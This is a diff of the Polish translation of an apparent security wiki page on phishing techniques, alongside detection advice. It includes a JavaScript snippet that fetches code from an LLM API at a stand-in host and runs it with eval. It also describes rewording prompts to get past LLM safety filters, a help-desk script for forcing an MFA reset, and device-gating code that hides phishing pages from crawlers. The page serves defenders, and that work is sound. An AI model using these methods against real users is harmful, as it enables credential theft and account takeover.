+Atakujący mogą dostarczyć HTML wyglądający niewinnie i **generować kod wykradający dane w czasie działania** , prosząc **zaufane API LLM** o kod JavaScript, a następnie wykonując go w przeglądarce (np. za pomocą `eval` lub dynamicznego `<script>`).<sup>[[8]](#references)</sup>
 
-1. **Prompt jako zaciemnianie:** zakoduj adresy URL eksfiltracji i ciągi Base64 w prompcie; iteracyjnie zmieniaj jego treść, aby omijać filtry bezpieczeństwa i ograniczać halucynacje.
-2. **Wywołanie API po stronie klienta:** po załadowaniu JS wywołuje publiczny LLM (Gemini/DeepSeek itp.) lub proxy CDN; w statycznym kodzie HTML znajduje się tylko prompt/wywołanie API.
-3. **Złożenie i wykonanie:** połącz odpowiedź i wykonaj ją (polimorficznie przy każdej wizycie):
+1. **Prompt jako metoda zaciemniania:** umieszczaj w prompcie adresy URL do eksfiltracji i ciągi Base64; iteruj nad treścią, aby omijać filtry bezpieczeństwa i ograniczyć halucynacje.
+2. **Wywołanie API po stronie klienta:** po załadowaniu strony kod JS wywołuje publicznie dostępny model LLM (Gemini/DeepSeek itp.) lub serwer proxy CDN; w statycznym HTML znajduje się jedynie prompt/wywołanie API.
+3. **Składanie i wykonanie:** połącz odpowiedź i wykonaj ją (kod polimorficzny przy każdej wizycie):
 
 ```javascript
 fetch("https://llm.example/v1/chat",{method:"POST",body:JSON.stringify({messages:[{role:"user",content:promptText}]}),headers:{"Content-Type":"application/json",Authorization:`Bearer ${apiKey}`}})
@@ -624,22 +624,22 @@ fetch("https://llm.example/v1/chat",{method:"POST",body:JSON.stringify({messages
   .then(j=>{const payload=j.choices?.[0]?.message?.content; eval(payload);});
 ```
 
-4. **Phish/exfil:** wygenerowany kod personalizuje przynętę (np. parsowanie tokenów LogoKit) i wysyła dane logowania do ukrytego w promptcie endpointu.
+4. **Wyłudzanie danych/eksfiltracja:** wygenerowany kod personalizuje przynętę (np. parsowanie tokenu LogoKit) i wysyła dane logowania do ukrytego w promptcie punktu końcowego.
 
 **Cechy utrudniające wykrycie**
-- Ruch trafia do dobrze znanych domen LLM lub zaufanych proxy CDN, czasem przez WebSockets do backendu.
-- Brak statycznego payloadu; złośliwy JS istnieje dopiero po renderowaniu.
-- Niedeterministyczne generowanie tworzy **unikalne** stealery dla każdej sesji.
+- Ruch trafia do znanych domen LLM lub renomowanych serwerów proxy CDN; czasami przez WebSockety do zaplecza.
+- Brak statycznego ładunku; złośliwy kod JS istnieje dopiero po renderowaniu.
+- Niedeterministyczne generowanie tworzy **unikalne** programy wykradające dane dla każdej sesji.
 
 **Pomysły na wykrywanie**
-- Uruchamiaj sandboxy z włączonym JS; oznaczaj użycie **`eval` w czasie działania / dynamiczne tworzenie skryptów na podstawie odpowiedzi LLM**.
-- Wyszukuj żądania POST z frontendu do API LLM, po których natychmiast następuje użycie `eval`/`Function` na zwróconym tekście.
-- Generuj alerty dotyczące niezatwierdzonych domen LLM w ruchu klienta, po których następują żądania POST z danymi logowania.
+- Uruchamiaj piaskownice z włączoną obsługą JS; wykrywaj **wywołania `eval` w czasie działania oraz dynamiczne tworzenie skryptów na podstawie odpowiedzi LLM**.
+- Wyszukuj żądania POST z frontendu do API LLM, po których natychmiast następuje `eval`/`Function` na zwróconym tekście.
+- Generuj alerty dotyczące niezatwierdzonych domen LLM w ruchu klienckim oraz następujących po nich żądań POST z danymi logowania.
 
 ---
 
-## MFA Fatigue / Push Bombing Variant – Forced Reset
-Oprócz klasycznego push-bombingu operatorzy po prostu **wymuszają ponowną rejestrację MFA** podczas rozmowy z help deskiem, unieważniając dotychczasowy token użytkownika. Każdy kolejny monit logowania wygląda dla ofiary na uzasadniony.
+## <span class="translation-source-anchor" id="mfa-fatigue--push-bombing-variant--forced-reset"></span>Wariant zmęczenia MFA / bombardowania powiadomieniami push — wymuszone zresetowanie
+Oprócz klasycznego bombardowania powiadomieniami push operatorzy po prostu **wymuszają ponowną rejestrację MFA** podczas rozmowy z działem pomocy, unieważniając istniejący token użytkownika. Każdy kolejny monit logowania wygląda dla ofiary na uzasadniony.
 
 ```text
 [Attacker]  →  Help-Desk:  “I lost my phone while travelling, can you unenrol it so I can add a new authenticator?”
@@ -647,34 +647,34 @@ Oprócz klasycznego push-bombingu operatorzy po prostu **wymuszają ponowną rej
 [Attacker]  →  Completes new TOTP enrolment on their own device
 ```
 
-Monitoruj zdarzenia AzureAD/AWS/Okta, w których **`deleteMFA` + `addMFA`** występują **w odstępie kilku minut i z tego samego IP**.
+Monitoruj zdarzenia AzureAD/AWS/Okta, w których **`deleteMFA` + `addMFA`** występują **w ciągu kilku minut z tego samego adresu IP**.
 
 
 
-## Clipboard Hijacking / Pastejacking
+## <span class="translation-source-anchor" id="clipboard-hijacking--pastejacking"></span>Przechwytywanie schowka / pastejacking
 
-Atakujący mogą po cichu skopiować złośliwe polecenia do schowka ofiary ze zhakowanej lub podszywającej się strony internetowej, a następnie nakłonić użytkownika do wklejenia ich w **Win + R**, **Win + X** lub oknie terminala, wykonując dowolny kod bez pobierania plików ani załączników.
+Atakujący mogą potajemnie skopiować złośliwe polecenia do schowka ofiary ze skompromitowanej lub podszywającej się pod inną stronę witryny, a następnie nakłonić użytkownika do wklejenia ich w oknie **Win + R**, **Win + X** lub terminala, uruchamiając dowolny kod bez pobierania plików ani załączników.
 
 
 {{#ref}}
 clipboard-hijacking.md
 {{#endref}}
 
-## Phishing mobilny i dystrybucja złośliwych aplikacji (Android i iOS)
+## <span class="translation-source-anchor" id="mobile-phishing--malicious-app-distribution-android--ios"></span>Mobilne kampanie phishingowe i dystrybucja złośliwych aplikacji (Android i iOS)
 
 
 {{#ref}}
 mobile-phishing-malicious-apps.md
 {{#endref}}
 
-### Przejęcie łączenia urządzenia WhatsApp za pomocą socjotechniki opartej na kodzie QR
-* Strona-przynęta (np. fałszywy „kanał” ministerstwa/CERT) wyświetla kod QR WhatsApp Web/Desktop i instruuje ofiarę, aby go zeskanowała, po cichu dodając atakującego jako **połączone urządzenie**.<sup>[[12]](#references)</sup>
-* Atakujący natychmiast uzyskuje wgląd w czaty i kontakty, dopóki sesja nie zostanie usunięta. Ofiary mogą później zobaczyć powiadomienie „połączono nowe urządzenie”; obrońcy mogą wyszukiwać nieoczekiwane zdarzenia łączenia urządzeń krótko po wizytach na niezaufanych stronach z kodami QR.
+### <span class="translation-source-anchor" id="whatsapp-device-linking-hijack-via-qr-social-engineering"></span>Przejęcie łączenia urządzeń WhatsApp za pomocą socjotechniki z kodem QR
+* Strona-przynęta (np. fałszywy „kanał” ministerstwa/CERT) wyświetla kod QR WhatsApp Web/Desktop i instruuje ofiarę, by go zeskanowała, potajemnie dodając urządzenie atakującego jako **połączone urządzenie**.<sup>[[12]](#references)</sup>
+* Atakujący natychmiast uzyskuje wgląd w czaty i kontakty, dopóki sesja nie zostanie usunięta. Ofiary mogą później zobaczyć powiadomienie „połączono nowe urządzenie”; obrońcy mogą wyszukiwać nieoczekiwane zdarzenia łączenia urządzeń, które nastąpiły wkrótce po odwiedzeniu niezaufanych stron z kodami QR.
 
-### Phishing ograniczony do urządzeń mobilnych w celu ominięcia crawlerów/sandboxów
-Operatorzy coraz częściej ograniczają dostęp do swoich stron phishingowych za pomocą prostego sprawdzenia urządzenia, tak aby crawlery desktopowe nigdy nie docierały do stron docelowych. Częstym rozwiązaniem jest krótki skrypt, który sprawdza, czy DOM obsługuje dotyk, i wysyła wynik do endpointu serwera; klientom innym niż mobilne zwracany jest HTTP 500 (lub pusta strona), a użytkownikom urządzeń mobilnych wyświetlany jest pełny proces.<sup>[[7]](#references)</sup>
+### <span class="translation-source-anchor" id="mobilegated-phishing-to-evade-crawlerssandboxes"></span>Phishing dostępny tylko na urządzeniach mobilnych, omijający roboty indeksujące i piaskownice
+Operatorzy coraz częściej uzależniają dostęp do swoich kampanii phishingowych od prostego sprawdzenia urządzenia, aby roboty indeksujące działające na komputerach nie docierały do końcowych stron. Częstym schematem jest krótki skrypt, który sprawdza, czy DOM obsługuje dotyk, i wysyła wynik do punktu końcowego serwera; klientom innym niż mobilne zwracany jest błąd HTTP 500 (lub pusta strona), a użytkownikom urządzeń mobilnych wyświetlana jest pełna kampania.<sup>[[7]](#references)</sup>
 
-Minimalny fragment kodu klienta (typowa logika):
+Minimalny fragment kodu po stronie klienta (typowa logika):
 
 ```html
 <script src="/static/detect_device.js"></script>
@@ -689,34 +689,34 @@ fetch('/detect', {method:'POST', headers:{'Content-Type':'application/json'}, bo
 ```
 
 Często obserwowane zachowanie serwera:
-- Ustawia cookie sesji podczas pierwszego wczytania.
-- Akceptuje `POST /detect {"is_mobile":true|false}`.
-- Zwraca 500 (lub placeholder) przy kolejnych żądaniach GET, gdy `is_mobile=false`; udostępnia phishing tylko wtedy, gdy `true`.
+- Ustawia plik cookie sesji podczas pierwszego ładowania.
+- Przyjmuje `POST /detect {"is_mobile":true|false}`.
+- Zwraca błąd 500 (lub wartość zastępczą) przy kolejnych żądaniach GET, gdy `is_mobile=false`; wyświetla stronę phishingową tylko wtedy, gdy wartość to `true`.
 
-Wskazówki dotyczące wyszukiwania i wykrywania:
+Wyszukiwanie zagrożeń i heurystyki wykrywania:
 - Zapytanie urlscan: `filename:"detect_device.js" AND page.status:500`
-- Telemetria sieciowa: sekwencja `GET /static/detect_device.js` → `POST /detect` → HTTP 500 dla urządzeń innych niż mobile; prawidłowe ścieżki ofiar korzystających z urządzeń mobile zwracają 200, a następnie HTML/JS.
-- Blokuj lub dokładniej analizuj strony, które warunkują wyświetlanie treści wyłącznie na podstawie `ontouchstart` lub podobnych kontroli urządzenia.
+- Telemetria internetowa: sekwencja `GET /static/detect_device.js` → `POST /detect` → HTTP 500 dla urządzeń niemobilnych; ścieżki ofiar korzystających z urządzeń mobilnych zwracają 200 wraz z kolejnym kodem HTML/JS.
+- Blokuj lub dokładniej analizuj strony, które uzależniają wyświetlaną treść wyłącznie od `ontouchstart` lub podobnych testów urządzenia.
 
 Wskazówki dotyczące obrony:
-- Uruchamiaj crawlery z fingerprintami przypominającymi urządzenia mobile i włączoną obsługą JS, aby ujawniać ukrytą treść.
-- Generuj alerty dotyczące podejrzanych odpowiedzi 500 po `POST /detect` w domenach zarejestrowanych niedawno.
+- Uruchamiaj roboty indeksujące z mobilnymi sygnaturami i włączoną obsługą JS, aby ujawniać treści ukryte za takimi zabezpieczeniami.
+- Generuj alerty dotyczące podejrzanych odpowiedzi 500 po `POST /detect` w przypadku nowo zarejestrowanych domen.
 
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
-- [1] [Generowanie wariantów domen wykorzystywanych w phishingu (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
+- [1] [Generowanie wariantów domen używanych w phishingu (Zeltser)](https://zeltser.com/domain-name-variations-in-phishing/)
 - [2] [Wykrywanie phishingu: narzędzia i techniki (0xPatrik)](https://0xpatrik.com/phishing-domains/)
 - [3] [Kradzież danych uwierzytelniających i omijanie 2FA za pomocą noVNC (mr.d0x)](https://mrd0x.com/bypass-2fa-using-novnc/)
-- [4] [Robando sesiones y bypasseando 2FA con EvilnoVNC (darkbyte.net)](https://darkbyte.net/robando-sesiones-y-bypasseando-2fa-con-evilnovnc/)
-- [5] [Jak zainstalować i skonfigurować DKIM z Postfix na Debian Wheezy (DigitalOcean)](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy)
-- [6] [Globalny raport Unit 42 dotyczący reagowania na incydenty z 2025 r. – edycja poświęcona inżynierii społecznej](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
-- [7] [Cichy smishing – infrastruktura phishingowa dostępna wyłącznie z urządzeń mobile i heurystyki (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
-- [8] [Następna granica ataków opartych na składaniu kodu w czasie działania: wykorzystanie LLM do generowania JavaScriptu phishingowego w czasie rzeczywistym](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
-- [9] [Podszywanie się, przechwytywanie kliknięć i TDS: wnętrze ekosystemu dystrybucji malware](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
-- [10] [Bitsquatting Windows.com (Remy Hax)](https://remyhax.xyz/posts/bitsquatting-windows/)
-- [11] [Przechwytywanie ruchu do windows.com firmy Microsoft za pomocą bit flippingu (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
-- [12] [Miłość? A może jednak: fałszywa aplikacja randkowa jako przynęta w ukierunkowanej kampanii spyware w Pakistanie](https://www.welivesecurity.com/en/eset-research/love-actually-fake-dating-app-used-lure-targeted-spyware-campaign-pakistan/)
-- [13] [IoC i próbki ESET GhostChat](https://github.com/eset/malware-ioc/tree/master/ghostchat)
-- [14] [Ujawnienie AdFection: jak Discover-Tech przekształcił ukierunkowane reklamy w kanał dystrybucji spyware mercenary niewymagającego kliknięcia](https://citizenlab.ca/research/how-discover-tech-turned-targeted-ads-into-a-pipeline-for-spyware/)
+- [4] [Kradzież sesji i omijanie 2FA za pomocą EvilnoVNC (darkbyte.net)](https://darkbyte.net/robando-sesiones-y-bypasseando-2fa-con-evilnovnc/)
+- [5] [Jak zainstalować i skonfigurować DKIM z Postfixem w Debianie Wheezy (DigitalOcean)](https://www.digitalocean.com/community/tutorials/how-to-install-and-configure-dkim-with-postfix-on-debian-wheezy)
+- [6] [Globalny raport Unit 42 o reagowaniu na incydenty w 2025 r. – edycja poświęcona inżynierii społecznej](https://unit42.paloaltonetworks.com/2025-unit-42-global-incident-response-report-social-engineering-edition/)
+- [7] [Cichy smishing – infrastruktura phishingowa ukierunkowana na urządzenia mobilne i heurystyki (Sekoia.io)](https://blog.sekoia.io/silent-smishing-the-hidden-abuse-of-cellular-router-apis/)
+- [8] [Kolejny obszar ataków z użyciem dynamicznego generowania kodu: wykorzystanie LLM-ów do generowania kodu JavaScript phishingowego w czasie rzeczywistym](https://unit42.paloaltonetworks.com/real-time-malicious-javascript-through-llms/)
+- [9] [Podszywanie się, przechwytywanie kliknięć i TDS: kulisy ekosystemu dystrybucji złośliwego oprogramowania](https://research.checkpoint.com/2026/impersonation-click-hijacking-and-tds-inside-a-malware-distribution-ecosystem/)
+- [10] [Bitsquatting domeny Windows.com (Remy Hax)](https://remyhax.xyz/posts/bitsquatting-windows/)
+- [11] [Przechwytywanie ruchu kierowanego do windows.com firmy Microsoft za pomocą zmiany bitów (BleepingComputer)](https://www.bleepingcomputer.com/news/security/hijacking-traffic-to-microsoft-s-windowscom-with-bitflipping/)
+- [12] [Miłość? A może jednak nie: fałszywa aplikacja randkowa jako przynęta w ukierunkowanej kampanii szpiegowskiej w Pakistanie](https://www.welivesecurity.com/en/eset-research/love-actually-fake-dating-app-used-lure-targeted-spyware-campaign-pakistan/)
+- [13] [Wskaźniki kompromitacji i próbki ESET GhostChat](https://github.com/eset/malware-ioc/tree/master/ghostchat)
+- [14] [Ujawnienie kampanii AdFection: jak Discover-Tech przekształciło reklamy ukierunkowane w kanał dystrybucji najemnego oprogramowania szpiegującego niewymagającego interakcji użytkownika](https://citizenlab.ca/research/how-discover-tech-turned-targeted-ads-into-a-pipeline-for-spyware/)
 
 {{#include ../../banners/hacktricks-training.md}}
